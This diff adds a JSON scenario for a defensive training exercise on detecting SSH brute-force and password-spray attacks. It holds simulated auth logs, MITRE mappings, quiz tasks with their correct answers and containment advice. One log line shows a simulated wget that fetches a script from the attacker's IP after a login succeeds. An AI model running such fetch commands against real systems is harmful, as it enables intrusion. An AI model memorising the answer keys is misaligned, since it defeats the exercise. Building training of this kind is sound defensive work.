@@ -1,0 +1,42 @@
+{
+  "id": "brute_force_detection",
+  "title": "Brute-Force Detection",
+  "category": "Identity & Access",
+  "severity": "high",
+  "color": "#FF3B4E",
+  "accent": "#FF8A3D",
+  "visual": "authlog",
+  "tagline": "Many failed logins hit a virtual SSH service from a small set of addresses.",
+  "description": "Analyse simulated SSH authentication logs from a virtual server. Distinguish brute-force attempts from typos, identify the attacking pattern and choose detection thresholds and defensive responses.",
+  "mitre": [
+    {"tactic": "Credential Access", "technique": "T1110.001", "name": "Password Guessing"},
+    {"tactic": "Credential Access", "technique": "T1110.003", "name": "Password Spraying"},
+    {"tactic": "Initial Access", "technique": "T1078", "name": "Valid Accounts"}
+  ],
+  "evidence": [
+    {"label": "Service", "value": "sshd on virtual host EDGE-02"},
+    {"label": "Source A", "value": "198.51.100.24 - 320 failed logins for root in 4 minutes"},
+    {"label": "Source B", "value": "203.0.113.71 - 18 usernames tried once each (spray)"},
+    {"label": "Success", "value": "198.51.100.24 accepted password for 'deploy' at 03:41 (sandbox)"},
+    {"label": "Baseline", "value": "Normal: < 5 failures per user per hour"}
+  ],
+  "stages": [
+    {"name": "Password guessing", "description": "A simulated host tries many passwords for root.", "telemetry": ["EDGE-02 03:30:01  sshd[2211]: Failed password for root from 198.51.100.24 port 51022", "EDGE-02 03:30:02  sshd[2212]: Failed password for root from 198.51.100.24 port 51023", "EDGE-02 03:34:00  sshd: 320 failed attempts in 240 seconds (simulated)"], "alerts": [{"rule": "BF-501", "title": "SSH brute-force threshold exceeded", "severity": "high", "description": "One source made 320 failed logins in 4 minutes."}]},
+    {"name": "Password spraying", "description": "Another source tries a few common passwords across many usernames.", "telemetry": ["EDGE-02 03:35:00  sshd: failed password for admin from 203.0.113.71", "EDGE-02 03:35:05  sshd: failed password for backup from 203.0.113.71", "EDGE-02 03:35:10  sshd: 18 distinct usernames tried once each from same source"], "alerts": [{"rule": "BF-508", "title": "Password spray pattern", "severity": "medium", "description": "Many usernames with few attempts each from one source."}]},
+    {"name": "Successful compromise", "description": "A weak service account password was guessed and login succeeded.", "telemetry": ["EDGE-02 03:41:02  sshd[2890]: Accepted password for deploy from 198.51.100.24 port 51440 (sandbox)", "EDGE-02 03:41:10  sudo: deploy : TTY=pts/0 ; COMMAND=/bin/bash", "EDGE-02 03:42:00  wget hxxp://198.51.100.24/tool.sh (simulated)"], "alerts": [{"rule": "BF-515", "title": "Login success after many failures", "severity": "critical", "description": "Successful authentication followed 320 failures from the same IP."}]}
+  ],
+  "tasks": [
+    {"id": "bf1", "type": "multi", "prompt": "Which log findings show a brute-force or spraying attack?", "options": ["320 failed root logins from one IP in 4 minutes", "18 usernames tried once each from one IP", "One user mistyped their password twice", "Login success immediately after many failures from the same IP"], "correct": [0, 1, 3], "hint": "Use rate, distribution and correlation with success.", "explanation": "High volume per user, many usernames per source and success after failures are attack signals. Two typos are normal.", "mitre": "T1110"},
+    {"id": "bf2", "type": "single", "prompt": "The 'deploy' account succeeded after the brute force. What is the first priority?", "options": ["Block the IP only and leave the session", "Treat the account as compromised: lock it, kill sessions, rotate credentials and investigate host access", "Change the banner text", "Wait for the attacker to log out"], "correct": [1], "hint": "A successful login means the attacker may already be on the host.", "explanation": "Contain the compromised account and host, rotate credentials and investigate what the attacker did after login.", "mitre": "T1078"},
+    {"id": "bf3", "type": "single", "prompt": "Which controls best stop brute-force and spraying?", "options": ["SSH key-only authentication, MFA, rate limiting and banning repeated failures", "Allowing root password login on the internet", "Using shorter passwords", "Disabling audit logs"], "correct": [0], "hint": "Remove password guessing as an option.", "explanation": "Disable password SSH login where possible, require keys or MFA, rate-limit and block sources, and restrict management access by IP/VPN.", "mitre": "T1110"}
+  ],
+  "containment": [
+    {"id": "c1", "label": "Lock the compromised account, kill active sessions and rotate credentials", "detail": "Reset the deploy account and any secrets it can access.", "correct": true, "explanation": "Removes attacker access and invalidates stolen credentials."},
+    {"id": "c2", "label": "Block attacking source IPs and rate-limit SSH", "detail": "Use firewall and fail2ban-like controls.", "correct": true, "explanation": "Reduces ongoing attempts and buys time."},
+    {"id": "c3", "label": "Investigate host activity after the successful login", "detail": "Check commands, downloads, persistence and lateral movement.", "correct": true, "explanation": "A successful login may be only the first step; scope the compromise."},
+    {"id": "c4", "label": "Only add a CAPTCHA to the SSH banner", "detail": "Leave password auth enabled and session active.", "correct": false, "explanation": "The attacker is already authenticated; the active session must be terminated."}
+  ],
+  "detections": ["Auth logs: > N failures per user or per source per window.", "Spray detection: many usernames, few attempts each from one source.", "Correlation: successful login after failures from same source.", "Geo/ASN anomaly on management login."],
+  "defenses": ["SSH key-only auth, MFA for admin access, disable root login.", "Rate limiting, account lockout and source IP allow-lists/VPN.", "Strong unique passwords for service accounts; rotate regularly.", "Alert on success-after-failure patterns."],
+  "learning_objectives": ["Recognise brute-force and password-spray patterns in auth logs.", "Correlate failed attempts with successful compromise.", "Apply credential containment and access hardening."]
+}
